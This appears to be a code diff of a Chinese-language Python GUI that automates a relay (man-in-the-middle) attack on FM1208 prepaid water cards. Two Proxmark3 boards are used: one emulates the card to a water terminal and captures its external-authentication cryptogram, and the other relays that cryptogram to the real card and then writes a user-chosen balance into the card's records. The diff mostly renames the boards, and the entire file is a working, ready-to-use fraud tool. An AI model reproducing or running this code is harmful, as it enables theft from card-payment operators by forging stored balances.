@@ -1,19 +1,18 @@
 # -*- coding: utf-8 -*-
 """
-水卡 MITM 助手  (FM1208 / FMCOS 保活读写)
+水卡 MITM 助手  (FM1208 / FMCOS 保活读写 · 方法演示 GUI)
 Windows 桌面 GUI (tkinter)
 
-使用前：
-  1) 旧板(卡侧) USB 接好，真卡平放在旧板天线正中
-  2) 新板(模拟侧) 放在水控机感应区
-  3) 打开本程序 → 读取余额 / 修改余额
+硬件：两台 Proxmark3 Easy（均刷 iceman master，含 FLAG_SIM_APDU）
+  - Proxmark3 (01)｜读取板：USB 接电脑，真卡平放在其天线正中（勿动）
+  - Proxmark3 (02)｜模拟板：放在水控机（终端）感应区上（板上不放卡）
 
 底层流程（MITM 保活）：
-  旧板: SELECT 3F00 -> SELECT 3F01(waterapp) -> GET CHALLENGE, -k 保持射频场
-  新板: waterapp_sim -u <UID> -r <RND>   (假装成这张卡)
-  水控机: GET CHALLENGE(拿到同 RND) -> EXTERNAL AUTH (CE)
-  程序 : 抓 CE -> 立即回填旧板给真卡 (0082000008<CE>) -> 真卡 9000
-         读记录 / (可选) 改余额写记录 1+2 / 回读验证
+  读取板 (01):  SELECT 3F00 -> SELECT 3F01(waterapp) -> GET CHALLENGE，-k 保持射频场
+  模拟板 (02):  waterapp_sim -u <UID> -r <RND>   （冒充这张卡应答终端）
+  终端        :  GET CHALLENGE（拿到同一 RND）-> EXTERNAL AUTH (<CE>)
+  程序        :  截获 <CE> -> 立即经读取板回填真卡 (0082000008<CE>) -> 真卡回 9000
+                 读记录 / (可选) 构造记录并写 1+2 / 回读验证
 """
 import os, sys, re, time, json, queue, threading, subprocess, datetime
 import tkinter as tk
@@ -28,17 +27,14 @@ LOGDIR = os.path.join(BASE, 'logs')
 os.makedirs(LOGDIR, exist_ok=True)
 
 # ==== 本机路径配置（按你的环境修改，或设置同名环境变量）====
-# 旧板（PM3 Max / 卡侧）客户端
-OLD_EXE = os.environ.get('PM3_OLD_EXE', r'<PM3_MAX_CLIENT>\proxmark3.exe')
-OLD_CWD = os.environ.get('PM3_OLD_CWD', r'<PM3_MAX_CLIENT>')
-# 新板（PM3 Easy / iceman master / 模拟侧）客户端
-NEW_EXE = os.environ.get('PM3_NEW_EXE', r'<PROXSPACE>\pm3\proxmark3\client\proxmark3.exe')
-NEW_CWD = os.environ.get('PM3_NEW_CWD', r'<PROXSPACE>\pm3\proxmark3\client')
-NEW_PATH_PRE = os.environ.get('PM3_NEW_PATH_PRE', r'<PROXSPACE>\msys2\ucrt64\bin;<PROXSPACE>\msys2\usr\bin')
+# 两块 Proxmark3 Easy 使用同一份 iceman master 客户端（ProxSpace2 自编译）
+CLIENT_EXE = os.environ.get('PM3_CLIENT_EXE', r'<PROXSPACE>\pm3\proxmark3\client\proxmark3.exe')
+CLIENT_CWD = os.environ.get('PM3_CLIENT_CWD', r'<PROXSPACE>\pm3\proxmark3\client')
+CLIENT_PATH_PRE = os.environ.get('PM3_CLIENT_PATH_PRE', r'<PROXSPACE>\msys2\ucrt64\bin;<PROXSPACE>\msys2\usr\bin')
 
-# 旧板的 USB 序列号特征（用于从两块板中分辨旧板 / 新板；不填则按枚举顺序兜底）
-OLD_BOARD_SERIAL_HINT = os.environ.get('PM3_OLD_SERIAL_HINT', '<YOUR_OLD_BOARD_SERIAL>')
-
+# Proxmark3 (01) 读取板的 USB 序列号特征：用于自动区分两块同型号板子；
+# 留空或保持占位符则按枚举顺序兜底（也可在界面下拉框手动选择 COM）
+READER_SERIAL_HINT = os.environ.get('PM3_READER_SERIAL_HINT', '<READER_BOARD_SERIAL>')
 CREATE_NO_WINDOW = 0x08000000 if os.name == 'nt' else 0
 
 
@@ -69,19 +65,21 @@ def list_boards():
 
 
 def pick_ports(boards):
-    """按序列号特征区分旧板 / 新板；认不出时按枚举顺序兜底"""
-    old = new = None
+    """按序列号特征区分读取板 (01) / 模拟板 (02)；认不出时按枚举顺序兜底"""
+    reader = emu = None
     others = []
+    hint = READER_SERIAL_HINT.strip()
+    valid_hint = bool(hint) and '<' not in hint
     for com, pnp in boards:
-        if OLD_BOARD_SERIAL_HINT.upper() in pnp.upper():
-            old = com
+        if valid_hint and hint.upper() in pnp.upper():
+            reader = com
         else:
             others.append(com)
-    if old is None and others:
-        old = others.pop(0)
-    if new is None and others:
-        new = others.pop(0)
-    return old, new
+    if reader is None and others:
+        reader = others.pop(0)
+    if emu is None and others:
+        emu = others.pop(0)
+    return reader, emu
 
 
 # --------------------------------------------------------------------------
@@ -216,25 +214,17 @@ def wait_resp_lines(c, start, timeout=2.0):
     return [l for l in c.lines_since(start) if '<<<' in l]
 
 
-def old_env():
+def client_env():
     e = dict(os.environ)
-    e['QT_QPA_PLATFORM_PLUGIN_PATH'] = OLD_CWD
-    e['QT_QPA_PLATFORM'] = 'windows'
+    e['PATH'] = CLIENT_PATH_PRE + ';' + e.get('PATH', '')
     return e
 
-
-def new_env():
-    e = dict(os.environ)
-    e['PATH'] = NEW_PATH_PRE + ';' + e.get('PATH', '')
-    return e
-
-
-def get_uid(old_port, log):
+def get_uid(reader_port, log):
     """用独立子进程跑一次 hf 14a info 读 UID"""
     for attempt in range(3):
         try:
-            r = subprocess.run([OLD_EXE, old_port, '-f', '--incognito', '-c', 'hf 14a info'],
-                               cwd=OLD_CWD, env=old_env(), capture_output=True, text=True,
+            r = subprocess.run([CLIENT_EXE, reader_port, '-f', '--incognito', '-c', 'hf 14a info'],
+                               cwd=CLIENT_CWD, env=client_env(), capture_output=True, text=True,
                                encoding='utf-8', errors='replace', timeout=20,
                                creationflags=CREATE_NO_WINDOW)
             m = re.search(r'UID:\s*([0-9A-Fa-f]{2}(?:\s+[0-9A-Fa-f]{2}){3,})', r.stdout.replace('\r', ''))
@@ -253,91 +243,91 @@ class FlowError(Exception):
     pass
 
 
-def run_flow(old_port, new_port, mode, target_raw, log):
+def run_flow(reader_port, emu_port, mode, target_raw, log):
     """
     mode: 'read' or 'write'
     返回 dict: uid, rnd, ce, rec_before(dict), rec_after(dict), wrote(bool), write_ok(bool), ...
     """
     ts = datetime.datetime.now().strftime('%Y%m%d_%H%M%S')
-    log('开始：旧板 %s（卡侧） / 新板 %s（模拟侧）' % (old_port, new_port))
+    log('开始：Proxmark3 (01) 读取板 %s / Proxmark3 (02) 模拟板 %s' % (reader_port, emu_port))
 
     log('读取卡 UID ...')
-    uid = get_uid(old_port, log)
+    uid = get_uid(reader_port, log)
     if not uid:
-        raise FlowError('读不到卡。请确认真卡平放在旧板天线正中（板子不要动），再试。')
+        raise FlowError('读不到卡。请确认真卡平放在读取板 (01) 天线正中（板子不要动），再试。')
     log('卡 UID: %s  (FM1208/FMCOS)' % uid)
 
-    old = None
-    new = None
+    reader = None
+    emu = None
     try:
-        old = ProcClient(OLD_EXE, OLD_CWD, old_env(), [OLD_EXE, old_port, '-f', '--incognito'],
-                         os.path.join(LOGDIR, 'flow_%s_old.log' % ts))
-        if not old.wait_re(r'Communicating|pm3 -->', 8):
-            raise FlowError('旧板客户端连不上（%s）。请检查旧板 USB 是否插好。' % old_port)
-        log('旧板已连接，开始选应用并取挑战 ...')
+        reader = ProcClient(CLIENT_EXE, CLIENT_CWD, client_env(), [CLIENT_EXE, reader_port, '-f', '--incognito'],
+                         os.path.join(LOGDIR, 'flow_%s_reader.log' % ts))
+        if not reader.wait_re(r'Communicating|pm3 -->', 8):
+            raise FlowError('读取板 (01) 客户端连不上（%s）。请检查 Proxmark3 (01) 的 USB 是否插好。' % reader_port)
+        log('读取板 (01) 已连接，开始选应用并取挑战 ...')
 
         # 1) SELECT 3F00 -> 3F01 -> GET CHALLENGE，-k 保持场
         rnd = None
         for attempt in range(1, 4):
-            p0 = old.pos()
-            old.send('hf 14a apdu -s -k -d 00A40000023F00')
+            p0 = reader.pos()
+            reader.send('hf 14a apdu -s -k -d 00A40000023F00')
             time.sleep(0.45)
-            old.send('hf 14a apdu -k -d 00A40000023F01')
-            r = old.wait_re(r'6F1084087761746572617070', 2.0, p0)
+            reader.send('hf 14a apdu -k -d 00A40000023F01')
+            r = reader.wait_re(r'6F1084087761746572617070', 2.0, p0)
             if not r:
                 log('  第 %d 次选 waterapp 未应答，重试 ...' % attempt)
                 continue
-            old.send('hf 14a apdu -k -d 0084000008')
-            r2 = old.wait_re(r'<<<\s*([0-9A-Fa-f]{16})9000', 2.5, r[0])
+            reader.send('hf 14a apdu -k -d 0084000008')
+            r2 = reader.wait_re(r'<<<\s*([0-9A-Fa-f]{16})9000', 2.5, r[0])
             if r2:
                 rnd = r2[1].group(1).upper()
                 break
             log('  第 %d 次 GET CHALLENGE 未应答，重试 ...' % attempt)
         if not rnd:
-            raise FlowError('真卡没有应答（SELECT/GH CHALLENGE 失败）。请把卡摆正贴紧旧板天线。')
+            raise FlowError('真卡没有应答（SELECT/GET CHALLENGE 失败）。请把卡摆正贴紧读取板 (01) 天线。')
         log('RND = %s （真卡挑战，已保持射频场）' % rnd)
 
-        # 2) 新板启动假卡
-        log('启动新板假卡模拟（waterapp_sim）...')
-        new = ProcClient(NEW_EXE, NEW_CWD, new_env(),
-                         [NEW_EXE, new_port, '-f', '--incognito', '-c',
+        # 2) 模拟板 (02) 启动假卡
+        log('启动模拟板 (02) 假卡模拟（waterapp_sim）...')
+        emu = ProcClient(CLIENT_EXE, CLIENT_CWD, client_env(),
+                         [CLIENT_EXE, emu_port, '-f', '--incognito', '-c',
                           'script run waterapp_sim -u %s -r %s' % (uid, rnd)],
-                         os.path.join(LOGDIR, 'flow_%s_new.log' % ts))
-        if not new.wait_re(r'WATERAPP_SIM ready', 15):
-            raise FlowError('新板假卡没有就绪。\n可能原因：新板停在上一次的模拟状态。\n'
-                            '解决方法：按一下新板（水控机那块）上的物理按钮，等 1 秒后再试。')
+                         os.path.join(LOGDIR, 'flow_%s_emu.log' % ts))
+        if not emu.wait_re(r'WATERAPP_SIM ready', 15):
+            raise FlowError('模拟板 (02) 假卡没有就绪。\n可能原因：模拟板停在上一次的模拟状态。\n'
+                            '解决方法：按一下 Proxmark3 (02) 模拟板上的物理按钮，等 1 秒后再试。')
         log('假卡就绪（UID %s，RND %s），等待水控机认证 ...' % (uid, rnd))
 
         # 3) 等水控机发出 EXTERNAL AUTH
-        r = new.wait_re(r'EXTERNAL_AUTH\s+([0-9A-Fa-f]+)', 60)
+        r = emu.wait_re(r'EXTERNAL_AUTH\s+([0-9A-Fa-f]+)', 60)
         if not r:
             raise FlowError('60 秒内没等到水控机的 EXTERNAL AUTH。\n'
-                            '请确认新板已贴在水控机感应区（不要放真卡），然后重试。')
+                            '请确认模拟板 (02) 已贴在水控机感应区（不要放真卡），然后重试。')
         apdu = r[1].group(1).upper()
         ce = apdu[10:] if (len(apdu) == 26 and apdu.startswith('0082000008')) else apdu[-16:]
         log('拦截到 EXTERNAL AUTH，CE = %s → 立即回填真卡 ...' % ce)
 
         # 4) 把 CE 发给真卡
-        p1 = old.pos()
-        old.send('hf 14a apdu -k -d 0082000008%s' % ce)
-        wait_resp_lines(old, p1, 3.0)
+        p1 = reader.pos()
+        reader.send('hf 14a apdu -k -d 0082000008%s' % ce)
+        wait_resp_lines(reader, p1, 3.0)
         time.sleep(0.25)
-        tail = old.lines_since(p1)
+        tail = reader.lines_since(p1)
         auth_ok = any(('9000' in l and '<<<' in l) for l in tail)
         if not auth_ok:
             raise FlowError('真卡拒绝了 CE（没有返回 9000）。可能密钥不同或卡被移动。')
         log('真卡 EXTERNAL AUTH → 9000  （认证通过，安全状态已提升）')
 
         # 5) 读当前记录
-        p2 = old.pos()
-        old.send('hf 14a apdu -k -d 00A40000020015')
-        wait_resp_lines(old, p2, 1.5)
+        p2 = reader.pos()
+        reader.send('hf 14a apdu -k -d 00A40000020015')
+        wait_resp_lines(reader, p2, 1.5)
         time.sleep(0.15)
         rec_before = None
         for attempt in range(1, 4):
-            p3 = old.pos()
-            old.send('hf 14a apdu -k -d 00B201BC00')
-            rr = old.wait_re(r'<<<\s*([0-9A-Fa-f]{34})9000', 2.5, p3)
+            p3 = reader.pos()
+            reader.send('hf 14a apdu -k -d 00B201BC00')
+            rr = reader.wait_re(r'<<<\s*([0-9A-Fa-f]{34})9000', 2.5, p3)
             if rr:
                 rec_before = rr[1].group(1).upper()
                 break
@@ -363,11 +353,11 @@ def run_flow(old_port, new_port, mode, target_raw, log):
                    newinfo['seq'], newinfo['checksum']))
             ok1 = False
             for attempt in range(1, 3):
-                p4 = old.pos()
-                old.send('hf 14a apdu -k -d 00DC01BC11%s' % rec_new)
-                wait_resp_lines(old, p4, 2.5)
+                p4 = reader.pos()
+                reader.send('hf 14a apdu -k -d 00DC01BC11%s' % rec_new)
+                wait_resp_lines(reader, p4, 2.5)
                 time.sleep(0.25)
-                t1 = old.lines_since(p4)
+                t1 = reader.lines_since(p4)
                 ok1 = any(('9000' in l and '<<<' in l) for l in t1)
                 if ok1:
                     break
@@ -379,11 +369,11 @@ def run_flow(old_port, new_port, mode, target_raw, log):
 
             ok2 = False
             for attempt in range(1, 3):
-                p5 = old.pos()
-                old.send('hf 14a apdu -k -d 00DC02BC11%s' % rec_new)
-                wait_resp_lines(old, p5, 2.5)
+                p5 = reader.pos()
+                reader.send('hf 14a apdu -k -d 00DC02BC11%s' % rec_new)
+                wait_resp_lines(reader, p5, 2.5)
                 time.sleep(0.25)
-                t2 = old.lines_since(p5)
+                t2 = reader.lines_since(p5)
                 ok2 = any(('9000' in l and '<<<' in l) for l in t2)
                 if ok2:
                     break
@@ -395,9 +385,9 @@ def run_flow(old_port, new_port, mode, target_raw, log):
 
             rec_after = None
             for attempt in range(1, 4):
-                p6 = old.pos()
-                old.send('hf 14a apdu -k -d 00B201BC00')
-                rb = old.wait_re(r'<<<\s*([0-9A-Fa-f]{34})9000', 2.5, p6)
+                p6 = reader.pos()
+                reader.send('hf 14a apdu -k -d 00B201BC00')
+                rb = reader.wait_re(r'<<<\s*([0-9A-Fa-f]{34})9000', 2.5, p6)
                 if rb:
                     rec_after = rb[1].group(1).upper()
                     break
@@ -414,25 +404,25 @@ def run_flow(old_port, new_port, mode, target_raw, log):
 
     finally:
         # 收尾：尝试优雅结束假卡脚本（发回车），等待片刻；再兜底终止
-        if new is not None:
+        if emu is not None:
             try:
-                new.send('')
+                emu.send('')
             except Exception:
                 pass
             try:
-                new.p.wait(timeout=1.2)
+                emu.p.wait(timeout=1.2)
             except Exception:
                 pass
-        if old is not None:
+        if reader is not None:
             try:
-                old.send('exit')
+                reader.send('exit')
             except Exception:
                 pass
             time.sleep(0.2)
-        if old is not None:
-            old.close()
-        if new is not None:
-            new.close()
+        if reader is not None:
+            reader.close()
+        if emu is not None:
+            emu.close()
 
 
 # --------------------------------------------------------------------------
@@ -445,8 +435,8 @@ class App:
         self.q = queue.Queue()
         self.busy = False
         self.boards = []
-        self.old_var = tk.StringVar()
-        self.new_var = tk.StringVar()
+        self.reader_var = tk.StringVar()
+        self.emu_var = tk.StringVar()
         self.status_var = tk.StringVar(value='就绪')
         self.result = None
 
@@ -495,14 +485,14 @@ class App:
         dev.pack(fill='x', pady=(10, 8))
         inner = tk.Frame(dev, bg=card)
         inner.pack(fill='x', padx=12, pady=10)
-        tk.Label(inner, text='旧板（卡侧）', bg=card, fg=txt, font=('Microsoft YaHei UI', 9, 'bold')).grid(row=0, column=0, sticky='w')
-        self.cb_old = ttk.Combobox(inner, textvariable=self.old_var, width=8, state='readonly', values=[])
-        self.cb_old.grid(row=0, column=1, padx=(6, 18))
-        tk.Label(inner, text='新板（模拟侧）', bg=card, fg=txt, font=('Microsoft YaHei UI', 9, 'bold')).grid(row=0, column=2, sticky='w')
-        self.cb_new = ttk.Combobox(inner, textvariable=self.new_var, width=8, state='readonly', values=[])
-        self.cb_new.grid(row=0, column=3, padx=(6, 18))
+        tk.Label(inner, text='Proxmark3 (01)｜读取板', bg=card, fg=txt, font=('Microsoft YaHei UI', 9, 'bold')).grid(row=0, column=0, sticky='w')
+        self.cb_reader = ttk.Combobox(inner, textvariable=self.reader_var, width=8, state='readonly', values=[])
+        self.cb_reader.grid(row=0, column=1, padx=(6, 18))
+        tk.Label(inner, text='Proxmark3 (02)｜模拟板', bg=card, fg=txt, font=('Microsoft YaHei UI', 9, 'bold')).grid(row=0, column=2, sticky='w')
+        self.cb_emu = ttk.Combobox(inner, textvariable=self.emu_var, width=8, state='readonly', values=[])
+        self.cb_emu.grid(row=0, column=3, padx=(6, 18))
         ttk.Button(inner, text='刷新设备', command=self.refresh_boards).grid(row=0, column=4)
-        tk.Label(inner, text='两块板子同时接到电脑；旧板放真卡，新板贴水控机。若新板提示未就绪，按一下新板上的物理按钮。',
+        tk.Label(inner, text='两块 Proxmark3 Easy 同时接到电脑；读取板 (01) 放真卡，模拟板 (02) 贴水控机。若模拟板提示未就绪，按一下它的物理按钮。',
                  bg=card, fg=sub, font=('Microsoft YaHei UI', 8)).grid(row=1, column=0, columnspan=5, sticky='w', pady=(6, 0))
 
         # ---- instructions ----
@@ -510,7 +500,7 @@ class App:
         ins.pack(fill='x', pady=(0, 8))
         tk.Label(ins, text='放置方法', bg='#e0ecff', fg='#1e3a8a', font=('Microsoft YaHei UI', 9, 'bold')).pack(anchor='w', padx=12, pady=(6, 0))
         tk.Label(ins,
-                 text='①  把真卡平放在「旧板」天线正中，贴紧不动        ②  「新板」放在水控机感应区上（不用放真卡）\n'
+                 text='①  把真卡平放在「Proxmark3 (01) 读取板」天线正中，贴紧不动        ②  「Proxmark3 (02) 模拟板」放在水控机感应区上（不用放真卡）\n'
                       '③  点下面「读取余额」（会触发水控机一次正常刷卡流程）    ④  输入目标金额后点「修改余额」，程序自动写卡并回读验证',
                  bg='#e0ecff', fg='#1e3a8a', font=('Microsoft YaHei UI', 9), justify='left').pack(anchor='w', padx=12, pady=(2, 8))
 
@@ -610,13 +600,13 @@ class App:
     def refresh_boards(self):
         self.boards = list_boards()
         coms = [c for c, _ in self.boards]
-        old, new = pick_ports(self.boards)
-        self.cb_old['values'] = coms
-        self.cb_new['values'] = coms
-        if old:
-            self.old_var.set(old)
-        if new:
-            self.new_var.set(new)
+        reader, emu = pick_ports(self.boards)
+        self.cb_reader['values'] = coms
+        self.cb_emu['values'] = coms
+        if reader:
+            self.reader_var.set(reader)
+        if emu:
+            self.emu_var.set(emu)
         if len(coms) >= 2:
             self.status_var.set('已检测到 2 块板子')
             self.status_lbl.configure(fg='#16a34a')
@@ -682,10 +672,10 @@ class App:
     def start(self, mode):
         if self.busy:
             return
-        old_port = self.old_var.get().strip()
-        new_port = self.new_var.get().strip()
-        if not old_port or not new_port:
-            self.append_log('!! 请先刷新并选择旧板/新板的串口')
+        reader_port = self.reader_var.get().strip()
+        emu_port = self.emu_var.get().strip()
+        if not reader_port or not emu_port:
+            self.append_log('!! 请先刷新并选择读取板 (01)/模拟板 (02) 的串口')
             return
         target_raw = None
         if mode == 'write':
@@ -705,7 +695,7 @@ class App:
 
         def work():
             try:
-                res = run_flow(old_port, new_port, mode, target_raw, self.log)
+                res = run_flow(reader_port, emu_port, mode, target_raw, self.log)
                 self.q.put(('result', res))
             except FlowError as e:
                 self.q.put(('error', str(e)))
